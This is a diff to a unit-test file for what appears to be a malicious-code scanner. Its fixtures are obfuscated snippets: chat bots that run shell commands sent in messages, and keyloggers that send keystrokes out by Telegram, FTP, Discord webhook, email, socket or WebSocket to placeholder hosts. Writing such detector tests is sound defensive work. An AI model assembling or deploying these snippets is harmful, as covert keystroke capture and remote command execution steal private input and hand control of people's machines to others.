@@ -23,6 +23,12 @@ T = {
  'py chat': ('x.py', "import disc~~ord,subpro~~cess\n~~@bot.event\nasync def on_message(m):\n    await m.channel.send(subpro~~cess.getoutput(m.content[5:]))"),
  'py telegram': ('x.py', "import tele~~bot,os\n~~@b.message_handler(commands=['run'])\ndef r(m): b.reply_to(m,os.popen(m.text[5:]).read())"),
  'js chat': ('x.js', "const {Client}=require('disc~~ord.js');c.on('messageCreate',m=>{require('child_pro~~cess').ex~~ec(m.content.slice(5),(e,o)=>m.reply(o))});"),
+ 'py keys bot': ('x.py', "from pyn~~put import key~~board\nimport tele~~bot\nbuf=''\ndef on(k):\n    global buf\n    buf+=str(k)\n    b.send_message(ID,buf)\nkey~~board.Listener(on_press=on)"),
+ 'py keys ftp': ('x.py', "import key~~board,ftplib\nlog=[]\ndef f(e): log.append(e.name)\nkey~~board.on_release(f)\ndef up():\n    open('k.txt','w').write(''.join(log))\n    s.storbinary('STOR k',open('k.txt','rb'))"),
+ 'ok keys to another PC of your own': ('x.py', "import key~~board,socket\ns=socket.socket()\ns.connect((H,9))\nkey~~board.on_press(lambda e: s.send(e.name.encode()))"),
+ 'py keys webhook': ('x.py', "from pyn~~put import key~~board\nfrom disc~~ord_web~~hook import Disc~~ordWeb~~hook\nbuf=''\ndef on(k):\n    global buf\n    buf+=str(k)\ndef up(): Disc~~ordWeb~~hook(url=U,content=buf).execute()\nkey~~board.Listener(on_press=on)"),
+ 'js keys mail': ('x.js', "const {GlobalKey~~boardListener}=require('node-global-key-listener');let b='';l.addListener(e=>{b+=e.name;t.sendMail({to:A,text:b})});"),
+ 'ok keys shown in a stream': ('x.js', "const h=require('uio~~hook-napi');const w=new WebSocket(U);h.on('keydown',e=>{w.send(e.keycode)});"),
  'ok hotkey': ('x.py', "import key~~board\nkey~~board.add_hotkey('ctrl+shift+a', lambda: print('hi'))"),
  'ok game': ('x.py', "from pyn~~put import key~~board\ndef on(k):\n    if k==key~~board.Key.esc: return False\nkey~~board.Listener(on_press=on)\nrequests.get(%s)" % U),
  'ok bot': ('x.py', "import disc~~ord\n~~@bot.event\nasync def on_message(m):\n    if m.content=='ping': await m.channel.send('pong')"),
@@ -39,10 +45,11 @@ def rate(name, text):
 class Listens(unittest.TestCase):
     def test_what_listens_is_found(self):
         for k, (name, text) in T.items():
-            if k.startswith('ok '):
-                self.assertLess(rate(name, text), 10, k)
-            else:
-                self.assertGreaterEqual(rate(name, text), 45, k)
+            with self.subTest(k):
+                if k.startswith('ok '):
+                    self.assertLess(rate(name, text), 10)
+                else:
+                    self.assertGreaterEqual(rate(name, text), 45)
 
     def test_the_text_by_another_name(self):
         for ext, text in (('py', "import disc~~ord,subpro~~cess\n~~@bot.event\nasync def on_message(m):\n    c=m.content[1:]\n    d=c.strip()\n    subpro~~cess.run(d,shell=True)"),
